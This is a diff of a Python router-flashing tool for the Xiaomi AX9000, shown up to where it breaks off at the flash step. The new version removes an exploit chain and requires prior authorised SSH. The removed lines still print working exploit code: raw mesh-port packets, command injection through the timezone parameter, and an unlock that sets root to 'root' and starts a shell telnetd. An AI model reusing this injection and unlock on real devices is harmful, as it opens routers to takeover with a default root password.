@@ -1,42 +1,59 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-Xiaomi AX9000 (RA70) Global -> Cin Dev 1.0.140 Gecis Araci
-Gelistirici: Google DeepMind & Antigravity
-Bootloader (SBL1/APPSBL) Korumali - Cift Yuva Guvenligi
+Xiaomi AX9000 (RA70) Global -> China Developer 1.0.140 Gecis ve Guvenlik Araci (v2.1)
+- Bootloader-guvenli (SBL1 / APPSBL / CDT / MIBIB / TZ bolumlerine dokunmaz)
+- Cift Yuva (Dual-Boot) izolasyonu + ubinfo -a donanim NAND geri okuma dogrulamasi
+- Flash sonrasi SSH kilitlenmesini ve Global dnsmasq cokmesini onleyen temiz /data/etc hazirlama
+- Sifreli SSH (Dropbear v2017.75 ssh-rsa uyumlu Paramiko 3.x), cift taraf SHA-256,
+  PC ham bdata yedegi, boot-only SSH kaliciligi ve gercekten kalici IPv4/IPv6 WAN kalkani.
 """
 
-import os
-import sys
-import time
-import socket
-import ssl
-import hashlib
-import random
-import re
-import json
-import threading
-import http.server
-import socketserver
-import requests
+import base64
 import datetime
+import getpass
+import glob
+import hashlib
+import http.server
+import ipaddress
+import os
+import re
+import shlex
+import socket
+import socketserver
+import struct
+import sys
+import tempfile
+import threading
+import time
 
-# Windows Konsol Uyumlulugu
-if sys.platform == 'win32':
+import paramiko
+import requests
+
+# Windows UTF-8 konsol destegi
+if sys.platform == "win32":
     try:
         import ctypes
         ctypes.windll.kernel32.SetConsoleOutputCP(65001)
         ctypes.windll.kernel32.SetConsoleCP(65001)
     except Exception:
         pass
-    os.system('')
+    os.system("")
 
-EXPECTED_MD5 = "dabb7639c015e4e93457e9e193315a27"
-EXPECTED_SIZE = 44040192
+VERSION = "2.1"
+EXPECTED_UBI_SHA256 = "3fcb6f0c45c5a9fae4fc5ce3f9562a4d608c7b83d6d4ce05bbcfb9009d5ef81c"
+EXPECTED_UBI_SIZE = 44040192
 
-# --- Renkli Konsol Destegi ---
+WEAK_PASSWORDS = {
+    "root", "admin", "password", "123456", "12345678",
+    "123456789", "qwerty", "xiaomi", "miwifi", "ax9000",
+}
+
+
+# --- Konsol Renkleri ---
 def color(text, code):
     return f"\033[{code}m{text}\033[0m"
+
 
 def c_green(text): return color(text, "1;32")
 def c_red(text): return color(text, "1;31")
@@ -44,270 +61,252 @@ def c_yellow(text): return color(text, "1;33")
 def c_cyan(text): return color(text, "1;36")
 def c_bold(text): return color(text, "1")
 
-# --- Payload Konumlandirma ---
-def get_payload_path():
-    # 1. PyInstaller Bundle (_MEIPASS)
-    if hasattr(sys, '_MEIPASS'):
-        p = os.path.join(sys._MEIPASS, "root_1.0.140.ubi")
-        if os.path.isfile(p):
-            return p
-    # 2. Calisilan dizin (Next to exe)
-    exe_dir = os.path.dirname(os.path.abspath(sys.argv[0]))
-    p1 = os.path.join(exe_dir, "root_1.0.140.ubi")
-    if os.path.isfile(p1):
-        return p1
-    # 3. Mevcut calisma dizini
-    if os.path.isfile("root_1.0.140.ubi"):
-        return os.path.abspath("root_1.0.140.ubi")
-    return None
 
-# --- Raw Socket Telnet Yonetimi (Python 3.13 Uyumlu) ---
-class SimpleTelnet:
-    def __init__(self, host, port=23, timeout=5):
-        self.sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        self.sock.settimeout(timeout)
-        self.sock.connect((host, port))
-
-    def read_until(self, expected_bytes, timeout=10):
-        self.sock.settimeout(0.5)
-        out = b""
-        start = time.time()
-        while time.time() - start < timeout:
-            try:
-                chunk = self.sock.recv(4096)
-                if not chunk:
-                    break
-                clean_chunk = bytearray()
-                i = 0
-                while i < len(chunk):
-                    if chunk[i] == 255 and i + 2 < len(chunk):
-                        i += 3
-                    elif chunk[i] == 255 and i + 1 < len(chunk):
-                        i += 2
-                    else:
-                        clean_chunk.append(chunk[i])
-                        i += 1
-                out += bytes(clean_chunk)
-                if expected_bytes in out:
-                    break
-            except socket.timeout:
-                continue
-            except Exception:
-                break
-        return out
-
-    def read_eager(self):
-        self.sock.settimeout(0.2)
-        out = b""
-        while True:
-            try:
-                chunk = self.sock.recv(4096)
-                if not chunk: break
-                out += chunk
-            except Exception:
-                break
-        return out
-
-    def write(self, data):
-        if isinstance(data, str):
-            data = data.encode('utf-8')
-        self.sock.sendall(data)
-
-    def exec_cmd(self, cmd, timeout=30):
-        self.read_eager()
-        self.write(cmd + "\r\n")
-        out = b""
-        start = time.time()
-        self.sock.settimeout(1.0)
-        while time.time() - start < timeout:
-            try:
-                chunk = self.sock.recv(4096)
-                if not chunk: break
-                out += chunk
-                if b"# " in out:
-                    break
-            except socket.timeout:
-                continue
-            except Exception:
-                break
-        return out.decode('utf-8', errors='ignore')
-
-    def close(self):
-        try:
-            self.sock.close()
-        except Exception:
-            pass
-
-# --- Xiaomi Gateway & Exploit Yoneticisi ---
-class XiaomiGateway:
-    def __init__(self, ip="192.168.31.1", password=""):
-        self.ip = ip
-        self.password = password
-        self.stok = None
-        self.device_info = {}
-        self.mac_address = None
-        self.nonce_key = None
-
-    def detect(self):
-        try:
-            r = requests.get(f"http://{self.ip}/cgi-bin/luci/web", timeout=4)
-            page = r.text
-            hw = re.findall(r'hardware = \'(.*?)\'', page) or re.findall(r'hardwareVersion: \'(.*?)\'', page)
-            self.device_info['hardware'] = hw[0].upper() if hw else 'Bilinmiyor'
-            rom = re.search(r'romVersion: \'(.*?)\'', page)
-            self.device_info['rom_version'] = rom.group(1).strip() if rom else 'Bilinmiyor'
-            mac = re.search(r'var deviceId = \'(.*?)\'', page)
-            self.mac_address = mac.group(1) if mac else None
-            self.device_info['mac'] = self.mac_address
-            key = re.search(r'key: \'(.*)\',', page)
-            self.nonce_key = key.group(1) if key else None
-            return True
-        except Exception:
-            return False
-
-    def login(self):
-        if not self.nonce_key or not self.mac_address:
-            if not self.detect():
-                return False, "Modeme erisilemedi!"
-
-        nonce = f"0_{self.mac_address}_{int(time.time())}_{random.randint(1000, 10000)}"
-        account_str = hashlib.sha1((self.password + self.nonce_key).encode('utf-8')).hexdigest()
-        pwd_hash = hashlib.sha1((nonce + account_str).encode('utf-8')).hexdigest()
-        post_data = {
-            'username': 'admin',
-            'password': pwd_hash,
-            'logtype': '2',
-            'nonce': nonce
-        }
-        try:
-            r = requests.post(f"http://{self.ip}/cgi-bin/luci/api/xqsystem/login", data=post_data, timeout=5)
-            res = r.json()
-            if res.get('code') == 0 and 'token' in res:
-                self.stok = res['token']
-                return True, self.stok
-            return False, f"Giris basarisiz (Kod: {res.get('code')})"
-        except Exception as e:
-            return False, str(e)
-
-    def get_netmode(self):
-        if not self.stok: return -1
-        try:
-            r = requests.get(f"http://{self.ip}/cgi-bin/luci/;stok={self.stok}/api/xqnetwork/get_netmode", timeout=4)
-            res = r.json()
-            if res.get('code') == 0:
-                return int(res.get('netmode', -1))
-        except Exception:
-            pass
-        return -1
-
-    def trigger_mesh_exploit(self):
-        print(c_cyan("[-] Mesh Port 19553 uzerinden netmode=4 tetikleniyor..."))
-        try:
-            sslctx = ssl.create_default_context()
-            sslctx.check_hostname = False
-            sslctx.verify_mode = ssl.CERT_NONE
-            sslctx.set_ciphers('DEFAULT')
-            tcp_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            sock = sslctx.wrap_socket(tcp_sock, server_hostname=self.ip)
-            sock.connect((self.ip, 19553))
-
-            p1 = bytes.fromhex('100100a3000438633a64653a66393a62663a35643a6236000038633a64653a66393a62663a35643a6237000061646435353662636461303730380000503151527567767a6d78746b35502f70316b2b46566a724a4c716d6568494546424a6563477062516a76383d000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000033433a43443a35373a32323a31433a36310000')
-            p2 = bytes.fromhex('10010020000538633a64653a66393a62663a35643a6236000038633a64653a66393a62663a35643a623700000100000000000000000000000000000000000000000000000000000000000000')
-            p3 = bytes.fromhex('10010020000738633a64653a66393a62663a35643a6236000038633a64653a66393a62663a35643a62370000017265637620636f6e6669672073796e6320636f72726563746c792e0a000000')
-
-            sock.sendall(p1)
-            sock.sendall(p2)
-            sock.sendall(p3)
-            sock.close()
-        except Exception as e:
-            print(c_yellow(f"[!] SSL Mesh port uyarisi: {e}"))
-
-        # Netmode kontrol
-        for _ in range(8):
-            time.sleep(1)
-            nm = self.get_netmode()
-            if nm == 4:
-                print(c_green("[+] netmode=4 (Mesh Kontrolcu Modu) basariyla aktif edildi!"))
-                return True
+# --- Dogrulama & Yardimci Fonksiyonlar ---
+def validate_ipv4(ip_str):
+    try:
+        ipaddress.IPv4Address(ip_str.strip())
+        return True
+    except ValueError:
         return False
 
-    def exec_mesh_cmd(self, cmd):
-        if not self.stok: return None
-        url = f"http://{self.ip}/cgi-bin/luci/;stok={self.stok}/api/misystem/set_sys_time"
-        params = {'timezone': f" ' ; {cmd} ; "}
-        try:
-            r = requests.get(url, params=params, timeout=5)
-            return r.json()
-        except Exception:
-            return None
 
-    def unlock_telnet_ssh(self, root_pwd="root"):
-        print(c_cyan("[-] Dropbear SSH ve Telnet servisleri aciliyor..."))
-        cmds = [
-            f"(echo {root_pwd}; sleep 1; echo {root_pwd}) | passwd root",
-            "sed -i 's/release/XXXXXX/g' /etc/init.d/dropbear",
-            "nvram set ssh_en=1; nvram set telnet_en=1; nvram set uart_en=1; nvram set boot_wait=on; nvram commit",
-            "/etc/init.d/dropbear enable",
-            "/etc/init.d/dropbear restart",
-            "/usr/sbin/telnetd -l /bin/sh",
-            "uci set xqnetwork.common.netmode=0; uci commit xqnetwork"
-        ]
-        for c in cmds:
-            self.exec_mesh_cmd(c)
-            time.sleep(0.3)
-        time.sleep(1.5)
+def validate_strong_password(pwd):
+    if not pwd or len(pwd) < 8:
+        return False, "Sifre en az 8 karakter olmalidir."
+    if pwd.lower() in WEAK_PASSWORDS:
+        return False, "Varsayilan veya zayif bir sifre kullanilamaz."
+    if any(ord(ch) < 32 or ord(ch) == 127 for ch in pwd):
+        return False, "Sifre kontrol karakteri iceremez."
+    return True, ""
 
-# --- Tek Dosyali HTTP Sunucusu ---
-class SingleFileServer:
-    def __init__(self, file_path, port=8998):
-        self.file_path = file_path
-        self.port = port
-        self.httpd = None
-        self.thread = None
 
-    def start(self):
-        class Handler(http.server.BaseHTTPRequestHandler):
-            fpath = self.file_path
-            def do_GET(self_inner):
-                if self_inner.path in ["/root_1.0.140.ubi", "/payload.ubi"]:
-                    try:
-                        size = os.path.getsize(self.fpath)
-                        self_inner.send_response(200)
-                        self_inner.send_header("Content-Type", "application/octet-stream")
-                        self_inner.send_header("Content-Length", str(size))
-                        self_inner.end_headers()
-                        with open(self.fpath, "rb") as f:
-                            while chunk := f.read(65536):
-                                self_inner.wfile.write(chunk)
-                    except Exception:
-                        self_inner.send_error(500)
-                else:
-                    self_inner.send_error(404)
-            def log_message(self_inner, format, *args):
-                pass
+def sh_quote(val):
+    return shlex.quote(val)
 
-        self.httpd = socketserver.TCPServer(("", self.port), Handler)
-        self.thread = threading.Thread(target=self.httpd.serve_forever)
-        self.thread.daemon = True
-        self.thread.start()
 
-    def stop(self):
-        if self.httpd:
+def compute_file_sha256(path):
+    h = hashlib.sha256()
+    with open(path, "rb") as f:
+        while True:
+            chunk = f.read(65536)
+            if not chunk:
+                break
+            h.update(chunk)
+    return h.hexdigest().lower()
+
+
+def extract_sha256_from_output(output):
+    m = re.search(r"\b([0-9a-fA-F]{64})\b", output or "")
+    return m.group(1).lower() if m else None
+
+
+def check_paramiko_dropbear_compat():
+    """
+    AX9000 Dropbear v2017.75 yalnizca ssh-rsa anahtarini sunar.
+    Paramiko 4.0+ ssh-rsa anahtar tipini Transport._key_info icinden kaldirdi.
+    """
+    key_info = getattr(paramiko.Transport, "_key_info", {})
+    if "ssh-rsa" in key_info:
+        return True, paramiko.__version__
+    return False, (
+        f"Kurulu Paramiko surumu ({paramiko.__version__}) eski AX9000 Dropbear (ssh-rsa) "
+        "sunucusunu desteklemiyor!\n"
+        "Cozum: pip install \"paramiko>=3.4.0,<4.0.0\" (veya pip install -r requirements.txt)"
+    )
+
+
+def extract_ubi_from_xiaomi_bin(bin_path, out_ubi_path):
+    """
+    Xiaomi HDR1 firmware kapsayicisindan (.bin) root.ubi / ubi bolumunu ayiklar.
+    """
+    with open(bin_path, "rb") as f:
+        header = f.read(48)
+        if len(header) < 48 or header[:4] != b"HDR1":
+            return False, "Dosya gecerli bir Xiaomi HDR1 (.bin) paketi degil."
+
+        file_offsets = struct.unpack("<8I", header[16:48])
+        for off in file_offsets:
+            if off == 0:
+                continue
+            f.seek(off)
+            entry_hdr = f.read(48)
+            if len(entry_hdr) < 48:
+                continue
+            magic, _flash_off, size, _ftype, _pad, raw_name = struct.unpack("<IIIHH32s", entry_hdr)
+            if magic != 0x0000BABE:
+                continue
+            name = raw_name.split(b"\x00", 1)[0].decode("ascii", errors="ignore").strip()
+            if name.lower() in ("root.ubi", "rootfs.ubi") or name.lower().endswith(".ubi"):
+                remaining = size
+                with open(out_ubi_path, "wb") as out_f:
+                    while remaining > 0:
+                        chunk = f.read(min(65536, remaining))
+                        if not chunk:
+                            return False, f"'{name}' bolumu eksik okundu."
+                        out_f.write(chunk)
+                        remaining -= len(chunk)
+                return True, f"HDR1 paketinden '{name}' ({size} bayt) cikarildi."
+
+    return False, "HDR1 paketinde .ubi bolumu bulunamadi."
+
+
+def locate_firmware_payload(search_dirs=None):
+    """
+    Programin yaninda veya calisma dizininde harici root_1.0.140.ubi veya
+    miwifi_ra70_all_develop_1.0.140.bin dosyasini arar (EXE icine gomulu ROM tasimaz).
+    """
+    if search_dirs is None:
+        exe_dir = os.path.dirname(os.path.abspath(sys.argv[0]))
+        cwd = os.path.abspath(os.getcwd())
+        search_dirs = [exe_dir] if exe_dir == cwd else [exe_dir, cwd]
+
+    ubi_candidates = ("root_1.0.140.ubi", "root.ubi")
+    bin_candidates = ("miwifi_ra70_all_develop_1.0.140.bin",)
+
+    for d in search_dirs:
+        for name in ubi_candidates:
+            p = os.path.join(d, name)
+            if os.path.isfile(p):
+                return p, "ubi"
+        for name in bin_candidates:
+            p = os.path.join(d, name)
+            if os.path.isfile(p):
+                return p, "bin"
+        # Benzer adli Xiaomi RA70 1.0.140 .bin dosyalarini da yakala
+        for p in sorted(glob.glob(os.path.join(d, "*1.0.140*.bin"))):
+            if os.path.isfile(p):
+                return p, "bin"
+    return None, None
+
+
+def prepare_verified_ubi(search_dirs=None):
+    """
+    root_1.0.140.ubi (veya .bin icinden cikarilan root.ubi) dosyasini tam boyut ve
+    SHA-256 ile dogrular. Basarisiz olursa gecici dosyayi temizler.
+    """
+    found_path, kind = locate_firmware_payload(search_dirs)
+    if not found_path:
+        return None, None, (
+            "'root_1.0.140.ubi' veya 'miwifi_ra70_all_develop_1.0.140.bin' bulunamadi.\n"
+            "Lutfen firmware dosyasini programla ayni klasore koyun."
+        )
+
+    cleanup_path = None
+    ubi_path = found_path
+
+    if kind == "bin":
+        tmp_fd, tmp_ubi = tempfile.mkstemp(prefix="ax9000_root_", suffix=".ubi")
+        os.close(tmp_fd)
+        ok, msg = extract_ubi_from_xiaomi_bin(found_path, tmp_ubi)
+        if not ok:
             try:
-                self.httpd.shutdown()
-                self.httpd.server_close()
+                os.remove(tmp_ubi)
+            except OSError:
+                pass
+            return None, None, f"HDR1 ayiklama hatasi: {msg}"
+        print(c_cyan(f"[-] {msg}"))
+        ubi_path = tmp_ubi
+        cleanup_path = tmp_ubi
+
+    actual_size = os.path.getsize(ubi_path)
+    if actual_size != EXPECTED_UBI_SIZE:
+        if cleanup_path:
+            try:
+                os.remove(cleanup_path)
+            except OSError:
+                pass
+        return None, None, (
+            f"Imaj boyutu uyumsuz! ({actual_size} bayt != beklenen {EXPECTED_UBI_SIZE} bayt)"
+        )
+
+    sha256_calc = compute_file_sha256(ubi_path)
+    if sha256_calc != EXPECTED_UBI_SHA256:
+        if cleanup_path:
+            try:
+                os.remove(cleanup_path)
+            except OSError:
+                pass
+        return None, None, (
+            "Imaj SHA-256 dogrulamasi BASARISIZ!\n"
+            f"  Hesaplanan : {sha256_calc}\n"
+            f"  Beklenen   : {EXPECTED_UBI_SHA256}"
+        )
+
+    return ubi_path, cleanup_path, None
+
+
+def parse_ubinfo_volumes(ubinfo_all_output):
+    """
+    `ubinfo -a /dev/ubi2` ciktisindan hacim sayisini ve {isim: vol_id} eslesmesini cikarir.
+    Not: `ubinfo /dev/ubi2` (-a olmadan) hacim isimlerini yazmaz!
+    """
+    vol_match = re.search(r"Volumes count:\s*(\d+)", ubinfo_all_output or "")
+    vol_count = int(vol_match.group(1)) if vol_match else 0
+
+    volumes = {}
+    current_id = None
+    for line in (ubinfo_all_output or "").splitlines():
+        m_id = re.search(r"Volume ID:\s*(\d+)", line)
+        if m_id:
+            current_id = int(m_id.group(1))
+            continue
+        m_name = re.search(r"Name:\s*(\S+)", line)
+        if m_name and current_id is not None:
+            volumes[m_name.group(1).strip()] = current_id
+            current_id = None
+    return vol_count, volumes
+
+
+# --- Sifreli SSH Oturumu (Dropbear v2017.75 Uyumlu Paramiko) ---
+class RouterSSH:
+    def __init__(self, host, password, username="root", port=22, timeout=10):
+        self.host = host
+        self.port = port
+        self.username = username
+        self.password = password
+        self.timeout = timeout
+        self.client = None
+
+    def connect(self):
+        ok_compat, info = check_paramiko_dropbear_compat()
+        if not ok_compat:
+            raise RuntimeError(info)
+
+        client = paramiko.SSHClient()
+        # Yerel LAN router yonetimi (firmware degisiminde host key degisebilir)
+        client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+        client.connect(
+            hostname=self.host,
+            port=self.port,
+            username=self.username,
+            password=self.password,
+            timeout=self.timeout,
+            allow_agent=False,
+            look_for_keys=False,
+            banner_timeout=10,
+            auth_timeout=10,
+        )
+        self.client = client
+
+    def exec_cmd(self, cmd, timeout=30):
+        if not self.client:
+            raise RuntimeError("SSH oturumu acik degil.")
+        _stdin, stdout, stderr = self.client.exec_command(cmd, timeout=timeout)
+        out = stdout.read().decode("utf-8", errors="ignore")
+        err = stderr.read().decode("utf-8", errors="ignore")
+        exit_status = stdout.channel.recv_exit_status()
+        combined = out + (("\n" + err) if err else "")
+        return combined, exit_status
+
+    def close(self):
+        if self.client:
+            try:
+                self.client.close()
             except Exception:
                 pass
+            self.client = None
 
-def get_local_lan_ip(target_ip="192.168.31.1"):
-    try:
-        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-        s.connect((target_ip, 80))
-        ip = s.getsockname()[0]
-        s.close()
-        return ip
-    except Exception:
-        return "192.168.31.2"
 
 def test_port(ip, port, timeout=2):
     try:
@@ -319,810 +318,1050 @@ def test_port(ip, port, timeout=2):
     except Exception:
         return False
 
-# --- ANA FLASH ISLEMI ---
-def do_flash_process(ip, web_pass):
-    print("\n" + "="*68)
-    print(c_bold("       XIAOMI AX9000 -> CIN GELISTIRICI (1.0.140 DEV) GECISI"))
-    print("="*68)
 
-    payload_path = get_payload_path()
-    if not payload_path or not os.path.isfile(payload_path):
-        print(c_red("\n[HATA] 'root_1.0.140.ubi' imaj dosyasi bulunamadi!"))
-        print(c_yellow("Lutfen 'root_1.0.140.ubi' dosyasini programin yanina koyun."))
-        return False
+def connect_ssh_session(ip, root_pass):
+    if not validate_ipv4(ip):
+        return None, f"Gecersiz IPv4 adresi: {ip}"
 
-    # Check payload MD5
-    print(c_cyan("[1/6] Imaj dosyasi butunlugu dogrulaniyor..."))
-    with open(payload_path, 'rb') as f:
-        md5_calc = hashlib.md5(f.read()).hexdigest()
-    if md5_calc.lower() != EXPECTED_MD5.lower():
-        print(c_red(f"[HATA] Imaj MD5 uyumsuz! ({md5_calc} != {EXPECTED_MD5})"))
-        return False
-    print(c_green(f"[+] Imaj dosyasi dogrulandi (MD5: {EXPECTED_MD5})"))
+    ok_compat, compat_msg = check_paramiko_dropbear_compat()
+    if not ok_compat:
+        return None, compat_msg
 
-    print(c_yellow("\n" + "="*68))
-    print(c_bold(c_yellow("  DIKKAT: AĞ VE KULLANICI AYARLARI SIFIRLANMASI HAKKINDA BILGI")))
-    print("="*68)
-    print(c_yellow("Global surumden Cin Gelistirici surumune gecerken eski yapilandirma"))
-    print(c_yellow("dosyalarinin cakisip cihazi kitlememesi icin Wi-Fi adi ve sifreniz"))
-    print(c_yellow("fabrika ayarlarina sifirlanacaktir. Gecis bittiginde ilk kurulumu yapmaniz gerekir."))
-    ans = input(c_bold("\nYukseltme islemine devam etmek istiyor musunuz? [E/H]: ")).strip().lower()
-    if ans not in ['e', 'evet', 'y', 'yes']:
-        print(c_red("Islem kullanici tarafindan iptal edildi."))
-        return False
+    if not test_port(ip, 22, timeout=3):
+        return None, (
+            f"{ip}:22 (SSH) portu kapali!\n"
+            "  Sifir / stok Global AX9000 modemlerde SSH fabrikasyon kapalidir.\n"
+            "  Bu arac guvenlik nedeniyle gizli exploit calistirmaz.\n"
+            "  Once acik kaynak xmir-patcher (https://github.com/openwrt-xiaomi/xmir-patcher)\n"
+            "  ile yetkili SSH erisimini acin, ardindan bu araci tekrar calistirin."
+        )
 
-    # Gateway login & exploit
-    gw = XiaomiGateway(ip, web_pass)
-    telnet_ok = test_port(ip, 23)
+    ssh = RouterSSH(ip, root_pass, username="root", port=22, timeout=8)
+    try:
+        ssh.connect()
+        return ssh, None
+    except paramiko.AuthenticationException:
+        return None, "SSH root sifresi hatali!"
+    except paramiko.ssh_exception.IncompatiblePeer as e:
+        return None, (
+            f"SSH algoritma uyumsuzlugu: {e}\n"
+            "  Lutfen Paramiko 3.x kurun: pip install \"paramiko>=3.4.0,<4.0.0\""
+        )
+    except Exception as e:
+        return None, f"SSH baglanti hatasi: {e}"
 
-    if not telnet_ok:
-        print(c_cyan("\n[2/6] Yonetici paneline baglaniliyor..."))
-        if not gw.detect():
-            print(c_red(f"[HATA] {ip} adresindeki modeme ulasilamadi. Kablo baglantinizi kontrol edin."))
-            return False
-        
-        # Verify hardware is RA70
-        hw_ver = gw.device_info.get('hardware', '').upper()
-        if hw_ver != 'RA70' and hw_ver != 'BILINMIYOR':
-            print(c_red(f"[HATA] Tespit edilen cihaz ({hw_ver}) bir Xiaomi AX9000 (RA70) degil!"))
-            print(c_red("Yanlis cihaza ROM yazilmasini onlemek icin islem durduruldu."))
-            return False
-        print(c_green(f"[+] Modem Tespit Edildi: {hw_ver} (Surum: {gw.device_info.get('rom_version')})"))
 
-        ok, msg = gw.login()
-        if not ok:
-            print(c_red(f"[HATA] Web arayuzune giris yapilamadi: {msg}"))
-            print(c_yellow("Ipucu: Belirlediginiz sifrenin dogru oldugundan emin olun."))
-            return False
-        print(c_green(f"[+] Giris basarili! (STOK: {msg[:10]}...)"))
+# --- Router Bilgi Okuyucu (Resmi init_info JSON + HTML Fallback) ---
+class XiaomiRouterInfo:
+    def __init__(self, ip="192.168.31.1"):
+        self.ip = ip
+        self.info = {}
 
-        print(c_cyan("[3/6] Guvenlik acigi (Mesh Exploit) tetikleniyor..."))
-        gw.trigger_mesh_exploit()
-        gw.unlock_telnet_ssh("root")
-        time.sleep(2)
-    else:
-        print(c_green("\n[2/6] Telnet portu (23) zaten acik, exploit adimi atlaniyor."))
-
-    # Telnet connection test
-    print(c_cyan("[4/6] Modemin konsoluna (Telnet) baglaniliyor..."))
-    tn = None
-    for attempt in range(5):
+    def detect(self, timeout=4):
+        # 1. Birincil kaynak: /cgi-bin/luci/api/xqsystem/init_info (gercek romversion & hardware)
         try:
-            tn = SimpleTelnet(ip, 23, timeout=4)
-            # Try login
-            data = tn.read_until(b"login: ", timeout=3)
-            if b"login: " in data:
-                tn.write("root\r\n")
-                pdata = tn.read_until(b"Password: ", timeout=3)
-                if b"Password: " in pdata:
-                    tn.write("root\r\n")
-            # Clear welcome
-            tn.read_until(b"# ", timeout=4)
-            break
-        except Exception:
-            time.sleep(1)
-
-    if not tn:
-        print(c_red("[HATA] Telnet konsoluna baglanilamadi!"))
-        return False
-    print(c_green("[+] Telnet kabugu basariyla acildi!"))
-
-    # SIKI DONANIM DOGRULAMASI (Model kesinlikle RA70 mi?)
-    model_raw = tn.exec_cmd("cat /proc/xiaoqiang/model 2>/dev/null || nvram get model", timeout=5)
-    model_lines = [l.strip() for l in model_raw.splitlines() if l.strip() and not l.startswith('#') and 'cat ' not in l and 'nvram ' not in l]
-    model_val = model_lines[0] if model_lines else ""
-    if not re.search(r'^\s*RA70\s*$', model_val, re.IGNORECASE):
-        print(c_red(f"\n[HATA] Bu cihaz bir Xiaomi AX9000 (RA70) degil!"))
-        print(c_red(f"Tespit Edilen Model: '{model_val}' (Beklenen: 'RA70')"))
-        print(c_red("Yanlis cihaza yanlis ROM yazilmasini onlemek amaciyla islem DURDURULDU."))
-        tn.close()
-        return False
-    print(c_green(f"[+] Donanim Modeli Guvenlik Dogrulamasi: Xiaomi AX9000 (Tam Eslesme: {model_val.upper()}) OK"))
-
-    # YEDEKLEME: NVRAM ve BData yedeklerinin bilgisayara indirilmesi
-    backup_folder = os.path.join(os.path.dirname(os.path.abspath(sys.argv[0])), "Yedekler")
-    os.makedirs(backup_folder, exist_ok=True)
-    ts = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
-    print(c_cyan(f"[-] Guvenlik icin modemin NVRAM ve BData yedekleri bilgisayara indiriliyor..."))
-    nvram_data = tn.exec_cmd("nvram show", timeout=10)
-    bdata_data = tn.exec_cmd("bdata show", timeout=10)
-
-    nvram_path = os.path.join(backup_folder, f"nvram_yedek_{ts}.txt")
-    bdata_path = os.path.join(backup_folder, f"bdata_yedek_{ts}.txt")
-
-    with open(nvram_path, "w", encoding="utf-8") as f:
-        f.write(nvram_data)
-    with open(bdata_path, "w", encoding="utf-8") as f:
-        f.write(bdata_data)
-
-    if os.path.getsize(nvram_path) < 100 or os.path.getsize(bdata_path) < 10:
-        print(c_red("[HATA] Yedek dosyalari bilgisayara duzgun kaydedilemedi!"))
-        tn.close()
-        return False
-    print(c_green(f"[+] Yedekler bilgisayara basariyla kaydedildi ve boyutlari dogrulandi:"))
-    print(c_green(f"    -> {nvram_path} ({os.path.getsize(nvram_path)} bayt)"))
-    print(c_green(f"    -> {bdata_path} ({os.path.getsize(bdata_path)} bayt)"))
-
-    # DİNAMİK /proc/mtd VE SIKI YUVA (SLOT) KONTROLÜ
-    mtd_out = tn.exec_cmd("cat /proc/mtd", timeout=5)
-    m_rootfs0 = re.search(r'(mtd\d+):\s+[0-9a-fA-F]+\s+[0-9a-fA-F]+\s+"rootfs"', mtd_out)
-    m_rootfs1 = re.search(r'(mtd\d+):\s+[0-9a-fA-F]+\s+[0-9a-fA-F]+\s+"rootfs_1"', mtd_out)
-
-    if not m_rootfs0 or not m_rootfs1:
-        print(c_red("[HATA] /proc/mtd icinde 'rootfs' ve 'rootfs_1' bolumleri tespit edilemedi!"))
-        print(c_red(f"MTD Tablosu:\n{mtd_out.strip()}"))
-        tn.close()
-        return False
-
-    mtd_slot0 = m_rootfs0.group(1)   # örn: mtd21
-    mtd_slot1 = m_rootfs1.group(1)   # örn: mtd22
-
-    cmdline = tn.exec_cmd("cat /proc/cmdline", timeout=5)
-    print(c_cyan(f"[-] Aktif Sistem Parametreleri: {cmdline.strip()[:60]}..."))
-
-    has_rootfs1 = bool(re.search(r'\bubi\.mtd=rootfs_1\b', cmdline))
-    has_rootfs0 = bool(re.search(r'\bubi\.mtd=rootfs\b(?!_)', cmdline))
-
-    if has_rootfs1 and not has_rootfs0:
-        active_slot = 1
-        target_slot = 0
-        target_mtd = mtd_slot0
-        slot_name = f"1. Yuva (rootfs / {target_mtd})"
-    elif has_rootfs0 and not has_rootfs1:
-        active_slot = 0
-        target_slot = 1
-        target_mtd = mtd_slot1
-        slot_name = f"2. Yuva (rootfs_1 / {target_mtd})"
-    else:
-        print(c_red("\n[HATA] Aktif yuva /proc/cmdline uzerinden guvenli sekilde tespit edilemedi!"))
-        print(c_red(f"cmdline ciktisi: '{cmdline.strip()}'"))
-        print(c_red("Calisan yuvaya yanlislikla yazma riskini onlemek icin islem DURDURULDU."))
-        tn.close()
-        return False
-
-    print(c_green(f"[+] Aktif Calisan Yuva: {active_slot}. Yuva"))
-    print(c_yellow(f"[*] Hedef Yazim Yuvasi : {slot_name}"))
-    print(c_yellow(f"[*] Aktif calisan yuva KORUNACAK, bosta duran {target_mtd} yuvasina yazilacak!"))
-
-    # Start HTTP server
-    local_ip = get_local_lan_ip(ip)
-    server = SingleFileServer(payload_path, port=8998)
-    server.start()
-    print(c_cyan(f"\n[-] Imaj aktarimi icin dahili HTTP sunucu baslatildi ({local_ip}:8998)..."))
-
-    # Download UBI into router
-    print(c_cyan("[5/6] 1.0.140 Dev imaji modeme aktariliyor (yaklasik 10-15 sn)..."))
-    dl_cmd = f"curl -s http://{local_ip}:8998/root_1.0.140.ubi -o /tmp/root_1.0.140.ubi || wget -q -O /tmp/root_1.0.140.ubi http://{local_ip}:8998/root_1.0.140.ubi"
-    tn.exec_cmd(dl_cmd, timeout=60)
-    server.stop()
-
-    # Check router MD5
-    print(c_cyan("[-] Modemdeki dosya butunlugu (MD5) kontrol ediliyor..."))
-    md5_router = tn.exec_cmd("md5sum /tmp/root_1.0.140.ubi", timeout=25)
-    if EXPECTED_MD5 not in md5_router:
-        print(c_red(f"[HATA] Modemdeki dosya MD5 dogrulamasi basarisiz! Cikti: {md5_router.strip()}"))
-        tn.exec_cmd("rm -f /tmp/root_1.0.140.ubi")
-        tn.close()
-        return False
-    print(c_green(f"[+] Modemdeki imaj MD5 dogrulamasi %100 BASARILI! ({EXPECTED_MD5})"))
-
-    # Flash to target mtd WITH STRICT RETURN CODE AND OUTPUT CHECK
